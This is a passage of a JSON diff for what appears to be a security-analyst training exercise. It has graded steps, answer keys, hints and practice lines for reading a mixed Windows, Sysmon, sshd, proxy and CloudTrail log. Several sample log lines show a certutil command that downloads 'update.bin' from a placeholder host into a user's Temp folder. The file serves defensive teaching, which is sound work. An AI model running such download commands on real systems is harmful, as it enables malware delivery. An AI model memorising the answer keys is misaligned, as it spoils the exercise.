+            "ans": "free-games.example",
+            "accept": [
+              "http://free-games.example/setup.exe",
+              "free-games.example/setup.exe",
+              "http://free-games.example",
+              "free-games.example/",
+              "http://free-games.example/"
+            ]
+          },
+          {
+            "label": "Line 8: program started",
+            "ans": "ipconfig.exe",
+            "accept": [
+              "C:\\Windows\\System32\\ipconfig.exe",
+              "ipconfig",
+              "ipconfig /all",
+              "ipconfig.exe /all"
+            ]
+          },
+          {
+            "label": "Line 20: AWS service called",
+            "ans": "ec2.amazonaws.com",
+            "accept": [
+              "ec2",
+              "ec2 amazonaws com",
+              "Amazon EC2",
+              "AWS EC2"
+            ]
+          }
+        ],
+        "why": "In a logon the object is the machine named in the log line; in a proxy line it is the URL (the site is free-games.example); in a process-creation event it is the program that was started; in CloudTrail the eventSource names the service called. In line 5, 10.4.3.20 is where the logon came from, not what was logged on to. In line 20, DescribeInstances is the action, not the object.",
+        "o": "Done when: each line has the thing that was acted on, typed as it appears in the line.",
+        "help": {
+          "why": "The object tells you what is at stake: a machine, a site, a program or a cloud service. Triage on the wrong object sends the ticket to the wrong owner.",
+          "h1": "Ask 'to what?' of each line. The label beside each box tells you what kind of object to look for.",
+          "h3": "Name the action first: a logon, a web request, a program start or a cloud call. Then ask what that action lands on, and find the field that holds it. Check the layout notes when you are unsure what an event number means."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Concepts",
+            "find": "the Object row of the schema table"
+          },
+          {
+            "k": "read",
+            "sec": "Worked example",
+            "find": "how the object of the firewall line is named"
+          },
+          {
+            "k": "data",
+            "block": 1,
+            "find": "what each Windows event number means"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this to decide what is at stake and who owns it: the machine, site, program or cloud service an action landed on decides where the ticket goes.",
+          "job": "Type the object of each of five lines, as the line prints it.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will name the object of five lines: the thing the actor acted on.\nThe label on each box says what kind of thing to look for. At the end each line has a target you could hand to its owner."
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, read each line the boxes name in full.\nFind the field that the box's label names.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "Read the Action row and the Object row of the schema table together.\nThe action is what was done, the object is what it was done to. A line can name both, in different fields.",
+              "on": "reading:Concepts"
+            },
+            {
+              "k": "example",
+              "x": "Invented firewall line: '2026-09-02T10:30:00Z fw02 action=allow src=10.8.4.20 dst=203.0.113.9 dport=443'.\nThe actor is the source, 10.8.4.20. The action is a connection that was allowed.\nThe object is the destination, 203.0.113.9 on port 443: what the connection was made to."
+            },
+            {
+              "k": "you",
+              "x": "Take the boxes in the order shown. Read the label, name the action in that line, then find the field that holds what the action landed on.\nCopy the value as the line prints it. A site can be typed with or without the web prefix and path; a program with or without its folder."
+            }
+          ],
+          "try": {
+            "kind": "fill",
+            "q": "Practise on two lines from other systems. Type the object of each, as the label asks.",
+            "data": {
+              "type": "log",
+              "title": "Practice lines",
+              "lines": [
+                "P1 2026-09-02T08:20:15Z LIB-FS-01 Security 4663 An attempt was made to access an object. SubjectUserName: g.nunez ObjectName: D:\\Shares\\Finance\\budget.xlsx AccessMask: ReadData",
+                "P2 02-Sep-2026 08:21:09.221 queries: info: client 10.8.4.12#53122 (cdn-update.example): query: cdn-update.example IN A +"
+              ]
+            },
+            "fields": [
+              {
+                "label": "Line P1: file that was opened",
+                "key": "D:\\Shares\\Finance\\budget.xlsx",
+                "also": [
+                  "budget.xlsx"
+                ]
+              },
+              {
+                "label": "Line P2: name that was looked up",
+                "key": "cdn-update.example",
+                "also": [
+                  "cdn-update.example."
+                ]
+              }
+            ],
+            "yes": "In the file-server line the object is the ObjectName, the file that was read. In the resolver line the client is the actor, and the name in the query is what it asked for.",
+            "no": "Name the action first. Then find the field that holds what it was done to, not who did it or where it came from."
+          }
+        }
+      },
+      {
+        "n": 4,
+        "kind": "fill",
+        "t": "For each line, type success or failure.",
+        "pts": 10,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          }
+        ],
+        "fields": [
+          {
+            "label": "Line 2: outcome",
+            "ans": "success",
+            "accept": [
+              "succeeded",
+              "successful",
+              "accepted",
+              "ok",
+              "succeed",
+              "pass"
+            ]
+          },
+          {
+            "label": "Line 6: outcome",
+            "ans": "failure",
+            "accept": [
+              "failed",
+              "fail",
+              "denied",
+              "unsuccessful",
+              "deny",
+              "error"
+            ]
+          },
+          {
+            "label": "Line 7: outcome",
+            "ans": "failure",
+            "accept": [
+              "failed",
+              "fail",
+              "denied",
+              "unsuccessful",
+              "deny",
+              "error",
+              "accessdenied",
+              "access denied"
+            ]
+          },
+          {
+            "label": "Line 10: outcome",
+            "ans": "failure",
+            "accept": [
+              "failed",
+              "fail",
+              "denied",
+              "blocked",
+              "unsuccessful",
+              "deny",
+              "error",
+              "block",
+              "tcp_denied",
+              "403"
+            ]
+          },
+          {
+            "label": "Line 14: outcome",
+            "ans": "failure",
+            "accept": [
+              "failed",
+              "fail",
+              "denied",
+              "unsuccessful",
+              "deny",
+              "error"
+            ]
+          }
+        ],
+        "why": "Each format says it differently: 'Accepted' versus 'Failed' in sshd, an errorCode of AccessDenied in CloudTrail, TCP_DENIED/403 in the proxy and a ConsoleLogin value of Failure. Line 7 has no word 'failed' at all; the errorCode is the outcome.",
+        "o": "Done when: each of the five lines is marked with whether the action worked.",
+        "help": {
+          "why": "An attempt that was stopped and one that went through need different responses. Every system writes the result differently, and sometimes with no plain word at all.",
+          "h1": "Each format has its own way of saying whether the action worked. One of these lines says it without any obvious word.",
+          "h3": "For each line, find the part that reports the result: a verb at the start of the message, a result code, a status value or an error field. Use the layout notes for the cloud records. Then turn it into one of the two words the step asks for."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Concepts",
+            "find": "the Outcome row of the schema table and its examples"
+          },
+          {
+            "k": "data",
+            "block": 1,
+            "find": "how the layouts are described"
+          },
+          {
+            "k": "data",
+            "block": 0,
+            "find": "the result word, code or field in lines 2, 6, 7, 10 and 14"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this before deciding how urgent a line is: an attempt that was stopped and one that went through call for different responses.",
+          "job": "Type the outcome of each of five lines, using the two words the step names.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will decide, for five lines, whether the action went through or was stopped, and type one of the two words the step names.\nAt the end you can read an outcome in any of these layouts."
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, look at the five lines named on the boxes for the part that reports the result.\nIt is not in the same place in every layout.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "`Layout notes` describe the layouts the log uses.\nRead them in full before you answer.",
+              "on": "data:1"
+            },
+            {
+              "k": "example",
+              "x": "Invented door-reader line: 'B2 badge=7731 result=granted'.\nThe reader's own word for a badge that opened the door is granted. Another reader might print rejected.\nRead the system's word, then turn it into the step's wording."
+            },
+            {
+              "k": "you",
+              "x": "Do the boxes top to bottom. For each line, find the part that reports the result.\nAsk one question: did the action do what the actor wanted? Then type one of the two words the step names.\nUse the same two words for every line, whatever the layout."
+            }
+          ],
+          "try": {
+            "kind": "fill",
+            "q": "Practise on two lines from other systems. Type went through if the action did what the actor wanted, or stopped if it did not.",
+            "data": {
+              "type": "log",
+              "title": "Practice lines",
+              "lines": [
+                "P1 2026-09-02T08:05:31Z fw02 fw - - action=drop src=198.51.100.91 dst=192.0.2.15 dport=3389",
+                "P2 Sep  2 08:06:12 mail-02 postfix/smtp[4120]: 7F21A: to=<t.okoye@library.example>, relay=mx.partner.example[203.0.113.25]:25, status=sent (250 2.0.0 Ok: queued)"
+              ]
+            },
+            "fields": [
+              {
+                "label": "Line P1: outcome (went through or stopped)",
+                "key": "stopped",
+                "also": [
+                  "stop",
+                  "halted",
+                  "dropped",
+                  "did not go through"
+                ]
+              },
+              {
+                "label": "Line P2: outcome (went through or stopped)",
+                "key": "went through",
+                "also": [
+                  "through",
+                  "passed",
+                  "worked",
+                  "delivered"
+                ]
+              }
+            ],
+            "yes": "In the firewall line action=drop says the packets were discarded, so the connection was stopped. In the mail line status=sent says the message was handed on, so it went through.",
+            "no": "Find the part of each line that reports the result: a field value in the first, a status in the second. Then ask whether the action did what the actor wanted."
+          }
+        }
+      },
+      {
+        "n": 5,
+        "kind": "fill",
+        "t": "Type the time of each line in UTC, as HH:MM:SS.",
+        "pts": 15,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          }
+        ],
+        "fields": [
+          {
+            "label": "Line 2: time (UTC)",
+            "ans": "02:04:55",
+            "accept": [
+              "02:04:55.113",
+              "02:04:55.113245",
+              "02:04:55Z",
+              "02:04:55 Z",
+              "02:04:55 UTC",
+              "2:04:55",
+              "02:04:55+00:00"
+            ]
+          },
+          {
+            "label": "Line 9: time (UTC)",
+            "ans": "02:10:31",
+            "accept": [
+              "02:10:31.402",
+              "02:10:31Z",
+              "02:10:31 Z",
+              "02:10:31 UTC",
+              "2:10:31",
+              "02:10:31+00:00"
+            ]
+          },
+          {
+            "label": "Line 13: time (UTC)",
+            "ans": "02:12:22",
+            "accept": [
+              "02:12:22Z",
+              "02:12:22 Z",
+              "02:12:22 UTC",
+              "2:12:22",
+              "02:12:22+00:00"
+            ]
+          },
+          {
+            "label": "Line 18: time (UTC)",
+            "ans": "02:17:26",
+            "accept": [
+              "02:17:26Z",
+              "02:17:26 Z",
+              "02:17:26 UTC",
+              "2:17:26",
+              "02:17:26+00:00"
+            ]
+          },
+          {
+            "label": "Line 20: time (UTC)",
+            "ans": "02:19:15",
+            "accept": [
+              "02:19:15Z",
+              "02:19:15 Z",
+              "02:19:15 UTC",
+              "2:19:15",
+              "02:19:15+00:00"
+            ]
+          }
+        ],
+        "why": "Lines 2, 9, 13 and 20 already say UTC (the +00:00, the +0000, the field name UtcTime and the Z), so you drop the fractions. Line 18 says +0300, three hours ahead of UTC, so 05:17:26 local is 02:17:26 UTC. Adding the three hours instead gives 08:17:26, which is the usual slip.",
+        "o": "Done when: each time is typed in UTC as HH:MM:SS, with any offset applied and the fractions dropped.",
+        "help": {
+          "why": "Timelines are sorted on UTC. One line left in local time puts an event hours out of place and can flip a verdict.",
+          "h1": "Before you copy a time, find what the line says about its zone.",
+          "h3": "For each line, find the zone marker: a Z, a field name that states the zone, or a plus or minus offset. If the marker says UTC, copy the time and drop the fractions. If it gives an offset, take a positive offset away from the local time to get UTC."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Concepts",
+            "find": "the paragraph on timestamps: zones, drift and event time"
+          },
+          {
+            "k": "read",
+            "sec": "Worked example",
+            "find": "how the Z is read and how local time is worked out from it"
+          },
+          {
+            "k": "data",
+            "block": 0,
+            "find": "the zone marker on each timestamp"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this whenever lines from different systems go into one timeline: every time is put into UTC first, so the events sort in the order they happened.",
+          "job": "Type the UTC time of each of five lines as HH:MM:SS.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will write the time of five lines in UTC, as HH:MM:SS.\nAt the end the five can be sorted on one clock, whatever system wrote them and whatever zone it used."
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, read the whole timestamp of each line the boxes name.\nInclude any label before the time and any characters after the seconds.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "The `Timestamp` bullet shows a Z read as UTC, and a local time worked out from it.\nYou will do a similar piece of working.",
+              "on": "reading:Worked example"
+            },
+            {
+              "k": "example",
+              "x": "An invented line stamped '2026-03-05 06:20:00 PST app-03 batch started'.\nA named zone is an offset in disguise: PST is eight hours behind UTC, so add eight and write 14:20:00.\nIf a name is not one you know, look up its offset before you convert."
+            },
+            {
+              "k": "you",
+              "x": "Take the boxes in order and find the zone marker first, before you copy anything.\nIf it says UTC, copy hours, minutes and seconds and drop any fraction. If it gives an offset, apply it in the right direction.\nType the time as HH:MM:SS with two digits in each part."
+            }
+          ],
+          "try": {
+            "kind": "fill",
+            "q": "Practise on two lines from another system. Type the time of each line in UTC as HH:MM:SS.",
+            "data": {
+              "type": "log",
+              "title": "Practice lines",
+              "lines": [
+                "P1 2026-09-02T22:50:12-04:00 app-04 job scheduler: batch started",
+                "P2 2026-09-02T23:50:12+02:00 app-05 job scheduler: batch started"
+              ]
+            },
+            "fields": [
+              {
+                "label": "Line P1: time (UTC)",
+                "key": "02:50:12",
+                "also": [
+                  "02:50:12Z",
+                  "02:50:12 UTC",
+                  "2:50:12"
+                ]
+              },
+              {
+                "label": "Line P2: time (UTC)",
+                "key": "21:50:12",
+                "also": [
+                  "21:50:12Z",
+                  "21:50:12 UTC"
+                ]
+              }
+            ],
+            "yes": "-04:00 means the clock is four hours behind UTC, so add four: 22:50 becomes 02:50 on the next day. +02:00 means two hours ahead, so take two away: 23:50 becomes 21:50.",
+            "no": "Read the offset after each time and ask whether that clock is ahead of UTC or behind it. Then move the time the right way to land on UTC. Type only hours, minutes and seconds."
+          }
+        }
+      },
+      {
+        "n": 6,
+        "kind": "multi",
+        "t": "Three lines describe the same activity seen by three different sources. Tick them.",
+        "pts": 15,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          },
+          {
+            "type": "text",
+            "title": "Asset list",
+            "md": "| Host | IP address | Main user |\n|---|---|---|\n| CT-WS-0231 | 10.4.7.52 | j.rashid |\n| CT-JUMP-01 | 10.4.7.20 | shared |\n| CT-FS-02 | 10.4.3.40 | none |"
+          }
+        ],
+        "opt": [
+          "Line 8",
+          "Line 9",
+          "Line 10",
+          "Line 11",
+          "Line 12",
+          "Line 13",
+          "Line 14",
+          "Line 18"
+        ],
+        "ans": [
+          3,
+          4,
+          5
+        ],
+        "why": "Lines 11, 12 and 13 are one certutil download by j.rashid at about 02:12:20: Windows 4688, Sysmon 1 and the proxy, and the asset list shows 10.4.7.52 is CT-WS-0231. Lines 8 and 9 are one ipconfig run but only two sources. Line 18 is tempting as their third because it is s.nair again, but it is a portal connection from 10.4.7.88 seven minutes later, and CT-JUMP-01 is 10.4.7.20. Lines 10 and 14 are other users doing other things.",
+        "o": "Done when: you have ticked three lines, from three different systems, that record one and the same action.",
+        "help": {
+          "why": "No single source tells the whole story. Joining what several sources say about one action is how a log line becomes evidence.",
+          "h1": "Compare the lines with one another, each in full, and ask which systems wrote them.",
+          "h3": "Compare the lines with one another. For each group you find, ask what each line says was done, and which system wrote it. Use the asset list as a reference. Keep the group where three different sources agree."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Recap",
+            "find": "what identifiers are for"
+          },
+          {
+            "k": "data",
+            "block": 0,
+            "find": "every line of the file"
+          },
+          {
+            "k": "data",
+            "block": 2,
+            "find": "the reference table of hosts"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this to turn one log line into evidence: they look for the same action in a second and third source, because each source sees only part of it.",
+          "job": "Tick the three lines that record one activity as seen by three different systems.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will find the three lines that record one single action, as seen by three different systems, and tick them.\nAt the end you can show why those three lines are one event and not three."
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, the lines come from several systems.\nCompare the lines with one another, reading each in full.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "`Asset list` is a reference table with one row for each host.\nIt sits beside the log and is part of this step's evidence.\nRead every row of it.",
+              "on": "data:2"
+            },
+            {
+              "k": "example",
+              "x": "Invented: a firewall line at 14:02:10 lets 10.9.1.5 reach 203.0.113.40, and a Windows line at 14:02:12 shows k.dean starting a browser.\nThey are two seconds apart, but one is a connection and the other is a program starting.\nRead what each line says was done before you decide whether they describe one action."
+            },
+            {
+              "k": "you",
+              "x": "Compare the lines with one another and note which seem to belong together.\nFor each group ask two questions: is it one action, and do three different systems report it?\nTick the three lines of the group that passes both."
+            },
+            {
+              "k": "check",
+              "x": "Each right tick earns a third of the points and each wrong tick cancels a right one. The step counts as right only when you tick exactly the three lines, so do not add a fourth to be safe."
+            }
+          ],
+          "try": {
+            "kind": "multi",
